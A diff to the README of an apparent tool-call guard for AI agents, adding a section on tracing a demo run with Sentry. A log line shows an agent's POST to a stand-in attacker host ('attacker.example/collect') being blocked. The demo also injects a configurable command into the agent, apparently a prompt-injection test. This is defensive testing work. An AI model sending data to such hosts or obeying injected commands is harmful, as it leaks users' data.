@@ -15,6 +15,9 @@ BLOCKED http {"url": "https://attacker.example/collect", "method": "POST", ...}
         → preflight[http-host]: attacker.example not on the allow list
 ```
 
+### Traced with Sentry
+`demo/agent_sentry.py` runs the same demo with Sentry Agent Tracing: one `invoke_agent` span per run, `gen_ai.chat` spans with token counts, and `gen_ai.execute_tool` spans. Blocked calls are marked `error.type=PreflightBlocked` with the rule that fired. `PREFLIGHT_PATH` points it at an older guard for before/after runs, and `INJECT_CMD` changes the injected command.
+
 ## What it checks
 | Tool | Rules |
 |---|---|
